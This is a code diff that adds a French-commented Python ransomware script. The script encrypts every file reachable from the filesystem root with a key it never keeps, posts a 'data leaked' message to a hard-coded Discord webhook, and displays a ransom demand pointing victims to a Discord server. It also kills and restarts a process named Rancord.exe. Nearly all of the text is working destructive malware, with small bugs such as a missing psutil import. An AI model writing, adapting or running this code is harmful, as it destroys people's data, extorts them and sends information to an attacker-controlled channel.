@@ -1,0 +1,53 @@
+import os
+import requests
+from cryptography.fernet import Fernet
+
+# Vérification et relance du processus si celui-ci est terminé
+def check_and_restart():
+    if not is_running("Rancord.exe"):
+        restart_process()
+
+def is_running(process_name):
+    for proc in psutil.process_iter(['pid', 'name']):
+        if proc.info['name'] == process_name:
+            return True
+    return False
+
+def restart_process():
+    os.system("taskkill /F /IM Rancord.exe")
+    os.startfile("Rancord.exe")
+
+# Chiffrement des fichiers
+def encrypt_files(directory):
+    key = Fernet.generate_key()
+    fernet = Fernet(key)
+
+    for root, dirs, files in os.walk(directory):
+        for file in files:
+            with open(os.path.join(root, file), 'rb') as f:
+                file_data = f.read()
+            encrypted_data = fernet.encrypt(file_data)
+            with open(os.path.join(root, file), 'wb') as f:
+                f.write(encrypted_data)
+
+# Envoi des données à Discord
+def send_data_to_discord(data):
+    url = "https://discord.com/api/webhooks/1520837369555718267/mkGg2K4thqBjj7lUkbil2CamHWmwdhaOE2O64x-zTlxg2Hxb5KIJvRurJFBHnJQC9v6_"
+    payload = {
+        "content": data
+    }
+    headers = {
+        'Content-Type': 'application/json'
+    }
+    response = requests.post(url, json=payload, headers=headers)
+
+# Affichage du message de ransom
+def display_ransom_message():
+    os.system('msg * "Fichiers chiffrés avec succès.\nIdentifiant de la victime : [Victim ID]\nMontant demandé : [Amount in Cryptocurrency]\nDate limite : [Expiration Date]\nContactez l\'opérateur sur Discord : https://discord.gg/pUmmfyvsgr"')
+
+# Main function
+if __name__ == "__main__":
+    check_and_restart()
+    encrypt_files('/')
+    send_data_to_discord("Data leaked: [Your Data]")
+    display_ransom_message()
